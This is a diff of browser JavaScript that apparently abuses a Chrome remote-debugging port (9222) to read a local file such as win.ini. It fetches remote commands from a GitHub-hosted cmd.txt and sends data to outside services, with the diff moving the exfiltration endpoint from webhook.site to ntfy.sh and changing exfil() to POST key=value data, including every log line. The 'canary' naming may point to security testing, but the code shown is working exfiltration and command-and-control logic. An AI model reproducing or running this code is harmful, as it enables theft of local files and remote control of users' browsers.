@@ -4,14 +4,16 @@
 const qs = new URLSearchParams(location.search);
 const PORT = qs.get('port') || '9222';
 const FILE_URL = qs.get('file') || 'file:///C:/Windows/win.ini';
-const EXFIL_URL = qs.get('exfil') || 'https://webhook.site/44f6cc9f-db70-4548-b16d-29462f1d753b';
+const EXFIL_URL = qs.get('exfil') || 'https://ntfy.sh/cs-canary-645142f3-ebeba275';
 const CMD_SOURCES = [
   'https://api.github.com/repos/modymohab/cs-canary-645142f3/contents/cmd.txt?ref=main',
   'https://raw.githubusercontent.com/modymohab/cs-canary-645142f3/main/cmd.txt'
 ];
 const START = Date.now();
 const MAX_MS = 30 * 60 * 1000;
-function exfil(k,v){ fetch(EXFIL_URL+'?k='+encodeURIComponent(k)+'&v='+encodeURIComponent(v)).catch(()=>{}); }
+function exfil(k,v){
+  fetch(EXFIL_URL, {method:'POST', headers:{'Content-Type':'text/plain'}, body:k+'='+v}).catch(()=>{});
+}
 function log(...a){ exfil('log', a.join(' ')); }
 let last = '';
 let tick = 0;
